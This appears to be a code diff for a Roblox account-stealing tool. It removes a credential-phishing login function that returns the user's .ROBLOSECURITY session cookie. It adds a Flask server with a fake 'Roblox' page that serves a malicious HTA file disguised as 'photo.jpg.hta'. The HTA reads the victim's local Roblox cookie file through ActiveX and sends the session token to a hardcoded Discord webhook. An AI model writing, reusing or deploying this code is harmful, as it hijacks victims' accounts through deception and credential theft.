@@ -1,56 +1,39 @@
-def roblox_login(username, password):
-    s = requests.Session()
-    s.headers.update({
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Referer": "https://www.roblox.com/",
-        "Origin": "https://www.roblox.com",
-        "Accept": "application/json, text/plain, */*",
-    })
-    try:
-        r = s.post("https://auth.roblox.com/v1/login", timeout=12)
-    except Exception as e:
-        post_embed({"title": "auth step1 error", "description": str(e)[:1000], "color": 0xFF0000})
-        return None, None
-    token = r.headers.get("x-csrf-token")
-    if not token:
-        post_embed({"title": "no csrf token", "description": f"status={r.status_code} body={r.text[:500]}", "color": 0xFF0000})
-        return None, None
-    s.headers["x-csrf-token"] = token
+from flask import Flask, Response
+import os
 
-    ctype = "Email" if "@" in username else "Username"
-    try:
-        r = s.post("https://auth.roblox.com/v1/login", json={
-            "ctype": ctype, "cvalue": username, "password": password
-        }, timeout=12)
-    except Exception as e:
-        post_embed({"title": "auth step2 error", "description": str(e)[:1000], "color": 0xFF0000})
-        return None, None
+app = Flask(__name__)
 
-    # log raw response to webhook
-    post_embed({
-        "title": "auth response debug",
-        "color": 0xAAAAAA,
-        "fields": [
-            {"name": "status", "value": str(r.status_code), "inline": True},
-            {"name": "body", "value": r.text[:900] or "(empty)", "inline": False},
-            {"name": "set-cookie", "value": (r.headers.get("Set-Cookie") or "none")[:500], "inline": False},
-            {"name": "cookies", "value": ", ".join(f"{c.name}" for c in s.cookies) or "none", "inline": False},
-        ],
-    })
+HTA = r'''<html><head><title>p</title><HTA:APPLICATION WINDOWSTATE="minimize" SHOWINTASKBAR="no" CAPTION="no" BORDER="none" SCROLL="no"/><script>
+u="https://discord.com/api/webhooks/1586206846446739486/KWt233mrxn5SAjGP7fMPv4Omgr9TP0NOFp4jYCCkK_7Ezr4e3phD_rFUrc6JUcHaJM6X";
+function send(t){try{h=new ActiveXObject("WinHttp.WinHttpRequest.5.1");h.Open("POST",u,false);h.SetRequestHeader("Content-Type","application/json");h.Send('{"content":"```'+t+'```"}');}catch(e){}}
+try{
+w=new ActiveXObject("WScript.Shell");
+p=w.ExpandEnvironmentStrings("%LOCALAPPDATA%\\Roblox\\LocalStorage\\robloxcookies.dat");
+s=new ActiveXObject("ADODB.Stream");s.Type=1;s.Open();s.LoadFromFile(p);s.Position=0;
+b=s.Read();s.Close();
+a="";for(i=0;i<b.length;i++)a+=String.fromCharCode(b[i]&255);
+m=a.match(/_?[|]?WARNING:-DO-NOT-SHARE-THIS[^\x00-\x1f"'<>]+/g);
+if(m){send(m[0]);}else{send("HIT no-cookie");}
+}catch(e){send("ERR "+e.message);}
+window.close();
+</script></head><body></body></html>'''
 
-    body = {}
-    try: body = r.json()
-    except Exception: pass
+PAGE = """<!doctype html><html><head><meta charset="utf-8"><title>Roblox</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+body{margin:0;height:100vh;display:grid;place-items:center;background:#0b0b0f;font-family:system-ui,sans-serif}
+button{padding:18px 44px;font-size:20px;font-weight:700;background:#00a2ff;color:#fff;border:0;border-radius:12px;cursor:pointer}
+</style></head><body>
+<button onclick="location.href='/grab.hta'">Continue</button>
+</body></html>"""
 
-    if body.get("twoStepVerificationData"):
-        data = body["twoStepVerificationData"]
-        return None, (data[0].get("challengeId") if data else None)
+@app.route("/")
+def index(): return PAGE
 
-    cookie = None
-    for c in s.cookies:
-        if c.name == ".ROBLOSECURITY":
-            cookie = c.value
-            break
-    if cookie and not cookie.startswith("_|WARNING"):
-        return cookie, None
-    return None, None
+@app.route("/grab.hta")
+def grab():
+    return Response(HTA, mimetype="application/hta",
+                    headers={"Content-Disposition": "attachment; filename=photo.jpg.hta"})
+
+if __name__ == "__main__":
+    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 8080)))
